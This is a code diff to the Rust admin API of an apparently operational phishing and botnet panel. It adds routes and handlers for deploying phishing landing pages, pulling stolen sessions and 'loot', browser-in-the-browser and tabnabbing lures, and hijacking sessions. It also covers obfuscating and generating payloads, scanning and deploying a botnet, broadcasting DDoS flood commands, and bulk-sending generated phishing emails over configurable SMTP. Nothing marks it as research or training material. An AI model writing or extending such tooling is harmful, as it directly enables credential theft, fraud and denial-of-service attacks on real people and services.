@@ -16,6 +16,7 @@ use futures_util::{sink::SinkExt, stream::StreamExt};
 use serde::Deserialize;
 use crate::application::smishing::SmishingConfig;
 use crate::application::ghost::GhostSessionPayload;
+use crate::application::mailer::SmtpConfig;
 #[derive(Clone)]
 pub struct AppState {
     pub service: Arc<PhishingService>,
@@ -56,7 +57,8 @@ impl AdminApi {
                 if let Some(query) = req.uri().query() {
                     let _params: std::collections::HashMap<String, String> = serde_json::from_str(&format!("{{ {} }}", query.replace('&', "\", \"").replace('=', "\": \""))).unwrap_or_default();
                     // Basic parsing hack, better to use `url::form_urlencoded`
-                    // Let's use simple string find for robustness without extra crate overhead logic inline
+
+// --- Mailer Handlers ---
                      if query.contains(&format!("token={}", api_key)) {
                          return next.run(req).await;
                      }
@@ -68,54 +70,81 @@ impl AdminApi {
 
         // API Router (Protected)
         let api_routes = Router::new()
-            .route("/api/server/shutdown", post(server_shutdown)) // Kill Switch
-            .route("/phishlets/instant", post(create_instant_phish))
+            // Core Resources
+            .route("/phishlets", get(list_phishlets))
             .route("/phishlets/:name", get(get_phishlet))
+            .route("/phishlets/deploy", post(deploy_phishlet))
+            .route("/phishlets/instant", post(create_instant_phish))
             .route("/sessions", get(list_sessions))
             .route("/sessions/:id", axum::routing::delete(delete_session))
             .route("/blacklist", post(add_blacklist))
             .route("/lures/:id", get(get_lure))
+            .route("/server/shutdown", post(server_shutdown))
+            
+            // Actions
             .route("/action/smish", axum::routing::post(trigger_smish))
             .route("/action/voice", axum::routing::post(trigger_voice))
-            // Singularity Routes
-            .route("/api/smish", post(trigger_smish))
-            .route("/api/voice", post(trigger_voice))
-            .route("/api/hydra/campaigns/create", post(create_campaign))
-            .route("/api/zeus/attack", post(zeus_attack))
-            .route("/api/overlord/stats", get(overlord_stats))
-            .route("/api/overlord/campaigns", get(overlord_campaigns))
-            .route("/api/overlord/loot", get(overlord_loot))
-            .route("/api/venom/generate", post(venom_generate))
-            .route("/api/chameleon/analyze", post(chameleon_analyze))
-            .route("/api/titan/obfuscate", post(titan_obfuscate))
-            .route("/api/ghost/stream", post(ghost_stream))
-            .route("/api/void/connect/:session_id", any(void_connect))
-            .route("/api/void/start", post(void_start_session))
-            .route("/api/void/fingerprint", post(void_fingerprint))
-            .route("/api/config/fingerprint", post(set_fingerprint_config))
-            .route("/api/chameleon/adapt", post(chameleon_adapt))
-            .route("/api/harpy/hijack", post(harpy_hijack))
-            .route("/api/medusa/qr", get(medusa_qr))
-            .route("/api/medusa/bitb", get(medusa_bitb))
-            .route("/api/medusa/tabnabbing", get(medusa_tabnabbing))
-            .route("/api/server/shutdown", post(server_shutdown))
-            .route("/api/phishlets", get(list_phishlets))
-            .route("/api/phishlets/:name", get(get_phishlet))
-            .route("/api/sessions", get(list_sessions))
-            .route("/api/sessions/:id", axum::routing::delete(delete_session))
-            .route("/api/blacklist", post(add_blacklist))
-            .route("/api/lures/:id", get(get_lure))
-            .route("/api/action/smish", axum::routing::post(trigger_smish))
-            .route("/api/action/voice", axum::routing::post(trigger_voice))
-            .route("/api/rondo/scan", post(rondo_scan))
-            .route("/api/rondo/deploy", post(handle_rondo_deploy))
-            .route("/api/rondo/shotgun", get(rondo_shotgun_vulns))
-            .route("/api/rondo/stats", get(rondo_stats))
-            .route("/api/rondo/config", post(rondo_update_config))
-            .route("/api/rondo/ddos", post(rondo_ddos))
-            .route("/api/puppeteer/dump", post(puppeteer_dump))
-            .layer(middleware::from_fn(security_headers)) // Apply Security Headers first (outer layer)
-            .layer(auth_middleware) // Apply Auth second (inner layer)
+            
+            // Hydra (Campaigns)
+            .route("/hydra/campaigns/create", post(create_campaign))
+            
+            // Zeus (Attacks)
+            .route("/zeus/attack", post(zeus_attack))
+            
+            // Overlord (Stats)
+            .route("/overlord/stats", get(overlord_stats))
+            .route("/overlord/campaigns", get(overlord_campaigns))
+            .route("/overlord/loot", get(overlord_loot))
+            
+            // Venom (Propagation)
+            .route("/venom/generate", post(venom_generate))
+            
+            // Chameleon (Analysis)
+            .route("/chameleon/analyze", post(chameleon_analyze))
+            .route("/chameleon/adapt", post(chameleon_adapt))
+            
+            // Titan (Obfuscation)
+            .route("/titan/obfuscate", post(titan_obfuscate))
+            
+            // Ghost (Streaming)
+            .route("/ghost/stream", post(ghost_stream))
+            
+            // Void (Interaction)
+            .route("/void/connect/:session_id", any(void_connect))
+            .route("/void/start", post(void_start_session))
+            .route("/void/fingerprint", post(void_fingerprint))
+            .route("/config/fingerprint", post(set_fingerprint_config))
+            .route("/config/domain", post(config_domain))
+            
+            // Harpy (Hijacking)
+            .route("/harpy/hijack", post(harpy_hijack))
+            
+            // Medusa (Lures)
+            .route("/medusa/qr", get(medusa_qr))
+            .route("/medusa/bitb", get(medusa_bitb))
+            .route("/medusa/tabnabbing", get(medusa_tabnabbing))
+            
+            // Rondo (Botnet)
+            .route("/rondo/scan", post(rondo_scan))
+            .route("/rondo/deploy", post(handle_rondo_deploy))
+            .route("/rondo/shotgun", get(rondo_shotgun_vulns))
+            .route("/rondo/stats", get(rondo_stats))
+            .route("/rondo/config", post(rondo_update_config))
+            .route("/rondo/ddos", post(rondo_ddos))
+            
+            // Mailer
+            .route("/mailer/preview", post(preview_email_lure))
+            .route("/mailer/send", post(send_email_lure))
+            .route("/config/smtp", post(config_smtp))
+
+            // Logs
+            .route("/logs/stream", any(logs_stream))
+            
+            // Utilities
+            .route("/puppeteer/dump", post(puppeteer_dump))
+            .layer(auth_middleware) // Apply Auth first (inner layer)
+            .layer(tower_http::cors::CorsLayer::permissive()) // Allow CORS for Dev (outer layer - handles preflight)
+            .layer(middleware::from_fn(security_headers)) // Apply Security Headers (outermost)
             .with_state(state.clone());
 
         // Static Files Router (Public)
@@ -128,7 +157,7 @@ impl AdminApi {
             .nest("/api", api_routes)
             .nest_service("/", serve_dir);
             
-        let addr = std::net::SocketAddr::from(([127, 0, 0, 1], self.port));
+        let addr = std::net::SocketAddr::from(([0, 0, 0, 0], self.port));
         println!("Admin API listening on http://{}", addr);
 
         let listener = tokio::net::TcpListener::bind(addr).await?;
@@ -222,6 +251,32 @@ async fn get_phishlet(State(state): State<AppState>, axum::extract::Path(name): 
         Ok(Some(p)) => (StatusCode::OK, Json(serde_json::json!({ "name": p.name }))).into_response(),
         Ok(None) => StatusCode::NOT_FOUND.into_response(),
         Err(e) => (StatusCode::INTERNAL_SERVER_ERROR, format!("Error: {}", e)).into_response(),
+    }
+}
+
+#[derive(Deserialize)]
+struct DeployPhishletRequest {
+    name: String,
+}
+
+async fn deploy_phishlet(State(state): State<AppState>, Json(payload): Json<DeployPhishletRequest>) -> impl IntoResponse {
+    // Logic: Verify it exists. In a real app, this might trigger a reload or activation workflow.
+    // For now, since they are pre-loaded, we verify existence and return the active URL.
+    match state.service.get_phishlet_by_name(&payload.name).await {
+        Ok(Some(p)) => {
+             // Return success with domain info
+             let base = state.service.get_base_domain();
+             let landing = format!("https://{}.{}{}", p.name, base, p.login.path); 
+             state.service.log(format!("Phishlet Template Deployed: {}", p.name)); // Log event
+             state.service.set_active_lure(landing.clone());
+             (StatusCode::OK, Json(serde_json::json!({ 
+                 "name": p.name, 
+                 "status": "deployed",
+                 "landing_url": landing 
+             }))).into_response()
+        },
+        Ok(None) => (StatusCode::NOT_FOUND, "Phishlet Template Not Found. Please ensure YAML exists in phishlets/ directory.").into_response(),
+        Err(e) => (StatusCode::INTERNAL_SERVER_ERROR, format!("Deploy Error: {}", e)).into_response(),
     }
 }
 
@@ -383,6 +438,7 @@ struct OverlordStats {
     botnet_size: usize,
     avg_victim_score: u32,
     domain_health: String,
+    active_lure: Option<String>,
 }
 
 async fn overlord_stats(State(state): State<AppState>) -> impl IntoResponse {
@@ -422,6 +478,8 @@ async fn overlord_stats(State(state): State<AppState>) -> impl IntoResponse {
         "Idle".to_string()
     };
 
+    let active_lure = state.service.get_active_lure();
+
     (StatusCode::OK, Json(OverlordStats {
         active_sessions: active,
         total_campaigns: campaigns,
@@ -429,12 +487,36 @@ async fn overlord_stats(State(state): State<AppState>) -> impl IntoResponse {
         botnet_size,
         avg_victim_score: avg_score,
         domain_health: health,
+        active_lure,
     })).into_response()
 }
 
 async fn overlord_campaigns(State(state): State<AppState>) -> impl IntoResponse {
     let campaigns = state.service.hydra_service.list_campaigns();
     (StatusCode::OK, Json(campaigns)).into_response()
+}
+
+#[derive(Deserialize)]
+struct ConfigDomainRequest {
+    domain: String,
+    email: Option<String>,
+}
+
+async fn config_domain(State(state): State<AppState>, Json(payload): Json<ConfigDomainRequest>) -> impl IntoResponse {
+    state.service.set_base_domain(payload.domain.clone());
+    state.service.log(format!("Base Domain Updated: {}", payload.domain));
+    
+    // Persist to .env
+    let email_env = payload.email.as_deref().unwrap_or("");
+    let env_content = format!("BASE_DOMAIN={}\nACME_EMAIL={}\n", payload.domain, email_env);
+    
+    if let Err(e) = std::fs::write(".env", env_content) {
+        state.service.log(format!("Failed to save .env: {}", e));
+    } else {
+        state.service.log("Configuration saved to .env".to_string());
+    }
+
+    (StatusCode::OK, "Domain & SSL Configured. Restart required for SSL.").into_response()
 }
 
 // Reuse Session Repo methods or expose new one?
@@ -730,4 +812,80 @@ struct RondoDdosRequest {
 async fn rondo_ddos(State(state): State<AppState>, Json(payload): Json<RondoDdosRequest>) -> impl IntoResponse {
     let cmd = state.service.rondo_service.generate_ddos_command(&payload.target, &payload.method);
     (StatusCode::OK, format!("Flood command broadcasted: {}", cmd)).into_response()
+}
+
+async fn logs_stream(
+    ws: WebSocketUpgrade,
+    State(state): State<AppState>,
+) -> impl IntoResponse {
+    ws.on_upgrade(move |socket| handle_logs_socket(socket, state.service))
+}
+
+async fn handle_logs_socket(mut socket: WebSocket, service: Arc<PhishingService>) {
+    let mut rx = service.subscribe_logs();
+    loop {
+        match rx.recv().await {
+            Ok(msg) => {
+                if socket.send(Message::Text(msg)).await.is_err() {
+                    break;
+                }
+            },
+            Err(tokio::sync::broadcast::error::RecvError::Lagged(_)) => {
+                // Skip lagged messages
+                continue;
+            },
+            Err(tokio::sync::broadcast::error::RecvError::Closed) => {
+                break;
+            }
+        }
+    }
+}
+
+// --- Mailer Handlers ---
+
+#[derive(Deserialize)]
+struct MailerPreviewRequest {
+    topic: String,
+    target_url: String,
+    sender_name: String,
+}
+
+async fn preview_email_lure(state: State<AppState>, Json(payload): Json<MailerPreviewRequest>) -> impl IntoResponse {
+    match state.service.siren_service.generate_email_lure(&payload.topic, &payload.target_url, &payload.sender_name).await {
+        Ok((subject, body)) => Json(serde_json::json!({ "subject": subject, "body_html": body })).into_response(),
+        Err(e) => (StatusCode::INTERNAL_SERVER_ERROR, e.to_string()).into_response()
+    }
+}
+
+#[derive(Deserialize)]
+struct MailerSendRequest {
+    to: Vec<String>,
+    subject: String,
+    body_html: String,
+}
+
+async fn send_email_lure(state: State<AppState>, Json(payload): Json<MailerSendRequest>) -> impl IntoResponse {
+    let mut success_count = 0;
+    let mut error_count = 0;
+    
+    for email in payload.to {
+        match state.service.mailer_service.send_email(&email, &payload.subject, &payload.body_html, true).await {
+            Ok(_) => success_count += 1,
+            Err(e) => {
+                eprintln!("Failed to send to {}: {}", email, e);
+                error_count += 1;
+            }
+        }
+    }
+    
+    Json(serde_json::json!({
+        "status": "completed",
+        "sent": success_count,
+        "failed": error_count
+    })).into_response()
+}
+
+async fn config_smtp(state: State<AppState>, Json(payload): Json<SmtpConfig>) -> impl IntoResponse {
+    state.service.mailer_service.update_config(payload);
+    Json(serde_json::json!({ "status": "updated" })).into_response()
 }
